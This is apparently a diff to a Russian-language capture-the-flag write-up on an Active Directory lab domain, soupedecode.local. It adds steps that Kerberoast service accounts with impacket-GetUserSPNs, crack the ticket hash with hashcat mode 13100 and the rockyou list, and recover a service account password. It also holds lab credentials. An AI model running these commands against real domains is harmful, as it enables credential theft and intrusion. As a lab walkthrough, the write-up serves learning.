@@ -46,11 +46,23 @@ sudo smbclient //dc01.soupedecode.local/Users -U ybob317%ybob317
 
 9. При наличии действительных учетных данных домена я проверяю наличие учетных записей Kerberoastable с помощью 
 
-impacket-GetUserSPNs -request -outputfile kerberoastables.txt 'SOUPEDECODE.LOCAL/ybob317:ybob317'
+sudo impacket-GetUserSPNs -request -outputfile kerberoastables.txt 'SOUPEDECODE.LOCAL/ybob317:ybob317'
 
 <img width="1115" height="335" alt="1" src="https://github.com/user-attachments/assets/4fab888d-fb03-4f2f-9ca0-d1e7043e1814" />
 
-10. 
+10. Читаю созданный фвйл kerberoastables.txt и вижу формат krb5tgs что соответствует цифровому значению 13100 в hashcat, в соответствии с этим делаю команду 
+
+hashcat kerberoastables.txt /usr/share/wordlists/rockyou.txt -m 13100
+
+и получаю расшифрованный пароль Password123!!
+
+<img width="1260" height="170" alt="1" src="https://github.com/user-attachments/assets/53969e74-0c6c-47d3-843d-df91b19fea94" />
+
+11. Теперь я могу войти под пользователем file_svc зная его пароль
+
+
+
+
  
 
 
